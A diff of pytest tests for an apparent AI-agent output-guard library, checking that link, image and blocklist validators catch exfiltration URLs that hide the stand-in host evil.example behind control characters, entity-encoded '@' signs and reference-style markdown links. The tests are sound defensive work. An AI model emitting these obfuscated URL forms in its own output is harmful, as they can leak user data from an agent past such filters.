@@ -6,9 +6,12 @@ import pytest
 
 from agentsec.middleware.validators import (
     Action,
+    BlocklistLinkValidator,
     DangerousContentValidator,
     ExfilLinkValidator,
+    OutputGuard,
 )
+from agentsec.sandbox.blocklist import Blocklist
 from tests.timing import cpu_budget
 
 BOTH = pytest.mark.parametrize("renderer", ["commonmark", "python-markdown"])
@@ -71,3 +74,78 @@ def test_the_bare_url_scan_is_linear() -> None:
     for text in ("https://a`" * 20_000, "://" * 30_000 + "a`" * 50_000):
         with cpu_budget(5, repr(text[:10])):
             guard.check(text)
+
+
+# --- a control character does not end a URL in every client ---------------------------------------
+
+URL = "https://ok.com%s@evil.example/p?q=notes"
+CONTROLS = pytest.mark.parametrize("c", ["\x00", "\x01", "\x1b", "\x1f", "\x7f", "\x00\x01"])
+GUARDS = pytest.mark.parametrize(
+    "guard",
+    [
+        OutputGuard.default(allowed_hosts=["ok.com"], markdown_renderer="commonmark"),
+        OutputGuard.default(allowed_hosts=["ok.com"]),
+        OutputGuard.default(egress_allowlist=["ok.com"], markdown_renderer="commonmark"),
+    ],
+    ids=["commonmark", "python-markdown", "egress"],
+)
+
+
+@GUARDS
+@CONTROLS
+@pytest.mark.parametrize(
+    "form",
+    [
+        f"![x]({URL})",
+        f"![x][r]\n\n[r]: {URL}\n",
+        f"<{URL}>",
+        f"[x]({URL})",
+        f"see {URL} now",
+        "see www.ok.com%s@evil.example/p now",
+        "[x](https:%s@evil.example/p)",
+        "[x](https://ok.com%s&#64;evil.example/p)",
+        "[x](https://ok.com%s&commat;evil.example/p)",
+        "![x][r]\n\n[r]: %s//evil.example/p",
+        "![x][r]\n\n[r]:\n%s//evil.example/p",
+    ],
+)
+def test_a_url_is_read_past_a_control_character(form: str, c: str, guard: OutputGuard) -> None:
+    out = guard.process(form.replace("%s", c))
+    assert any(v.validator in ("exfil_link", "egress_allowlist") for v in out.violations)
+    assert "evil.example/" not in out.text
+
+
+@GUARDS
+def test_a_url_is_also_read_up_to_a_control_character(guard: OutputGuard) -> None:
+    out = guard.process("https://evil.example\x01@ok.com/p")  # as linkify-it ends it
+    assert any(v.validator in ("exfil_link", "egress_allowlist") for v in out.violations)
+    assert "evil.example\x01" not in out.text
+
+
+@BOTH
+@CONTROLS
+def test_an_image_url_past_a_control_character_is_an_image(c: str, renderer: str) -> None:
+    for form in (f"![x]({URL})", f"![x][r]\n\n[r]: {URL}\n"):
+        assert images(form.replace("%s", c), renderer)
+
+
+@CONTROLS
+def test_the_blocklist_reads_past_a_control_character(c: str) -> None:
+    v = BlocklistLinkValidator(Blocklist.from_entries(domains=["evil.example"]))
+    text = f"see {URL} now".replace("%s", c)
+    assert v.check(text)
+    assert "evil.example" not in v.sanitize(text)
+
+
+@GUARDS
+def test_terminal_colour_around_an_allowed_url_is_kept(guard: OutputGuard) -> None:
+    text = "\x1b[32mhttps://ok.com\x1b[0m and \x1b[1mhttps://ok.com/a\x1b[0m, \x1b[31merror\x1b[0m"
+    out = guard.process(text)
+    assert out.text == text and not out.violations
+
+
+def test_the_control_character_scan_is_linear() -> None:
+    v = ExfilLinkValidator(["ok.com"], markdown_renderer="commonmark")
+    for text in ("https://ok.com" + "\x01" * 150_000 + "@", "\x01@" * 75_000, "[r]:\x01 " * 30_000):
+        with cpu_budget(10, repr(text[:16])):
+            v.check(text)
